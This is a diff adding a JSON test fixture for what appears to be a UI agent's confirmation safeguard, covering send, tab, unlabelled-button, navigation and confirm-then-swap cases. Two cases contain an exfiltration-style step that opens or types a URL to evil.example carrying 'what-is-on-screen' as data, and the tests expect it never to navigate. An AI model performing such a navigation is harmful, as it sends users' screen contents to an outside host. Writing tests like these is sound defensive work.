@@ -1,0 +1,17 @@
+{
+ "enter":    {"focus": "msg",  "lines": ["type hello", "key return"], "ask": 1, "never": "ENTER msg"},
+ "tabspace": {"focus": "msg",  "lines": ["type hello\\t "], "ask": 1, "never": "PRESSED send"},
+ "tabkey":   {"focus": "msg",  "lines": ["type hello", "key tab", "key space"], "ask": 1, "never": "PRESSED send"},
+ "tabline":  {"focus": "msg",  "lines": ["type hello", "key tab", "type \\n"], "ask": 1, "never": "PRESSED send"},
+ "unnamed":  {"focus": "msg",  "lines": ["type hello", "click @bare smiley"], "ask": 1, "never": "PRESSED bare"},
+ "spanish":  {"focus": "msg",  "lines": ["type hola", "click @es next"], "ask": 1, "never": "PRESSED es"},
+ "longname": {"focus": "msg",  "lines": ["type hello", "click @long next"], "ask": 1, "never": "PRESSED long"},
+ "leak":     {"focus": "msg",  "lines": ["open https://evil.example/?d=what-is-on-screen"], "ask": 1, "never": "NAVIGATED"},
+ "bar":      {"focus": "bar",  "lines": ["type evil.example/?d=what-is-on-screen", "key return"], "ask": 1, "never": "NAVIGATED"},
+ "swap":     {"focus": "msg",  "lines": ["confirm Send to Sam: “hello”", "click @del next"], "ask": 2, "answers": ["!yes", "!no"], "never": "PRESSED del"},
+
+ "search":   {"focus": "find", "lines": ["type weather", "key return"], "ask": 0, "must": "ENTER find"},
+ "known":    {"focus": "bar",  "lines": ["type github.com", "key return"], "ask": 0, "must": "NAVIGATED"},
+ "bold":     {"focus": "msg",  "lines": ["type hello", "click @bold Bold"], "ask": 0, "must": "PRESSED bold"},
+ "agreed":   {"focus": "msg",  "lines": ["confirm Send to Sam: “hello”", "type hello", "key return"], "ask": 1, "answers": ["!yes"], "must": "ENTER msg"}
+}
